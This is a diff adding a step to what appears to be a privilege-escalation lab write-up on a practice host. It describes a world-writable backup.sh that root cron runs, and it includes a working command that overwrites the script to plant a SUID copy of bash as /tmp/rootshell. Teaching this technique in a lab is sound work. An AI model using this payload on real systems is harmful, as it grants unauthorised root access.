@@ -26,3 +26,24 @@ ls -la /opt/lab/bin/
 cat /etc/profile.d/lab-path.sh
 ls -ld /etc/update-motd.d/
 ```
+
+
+<img width="889" height="320" alt="image" src="https://github.com/user-attachments/assets/901404d7-184e-4d11-a137-5f342f516502" />
+
+# V1 = Writable Cron Script (backup.sh)
+
+Vulnerability: World-Writable script executed by root cron
+
+## Steps
+
+1. Overwrite `backup.sh` with a payload that copies `/bin/bash` and sets the SUID bit:
+
+```
+cat > /opt/lab/bin/backup.sh <<'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootshell && chmod u+s /tmp/rootshell
+EOF
+```
+
+
+
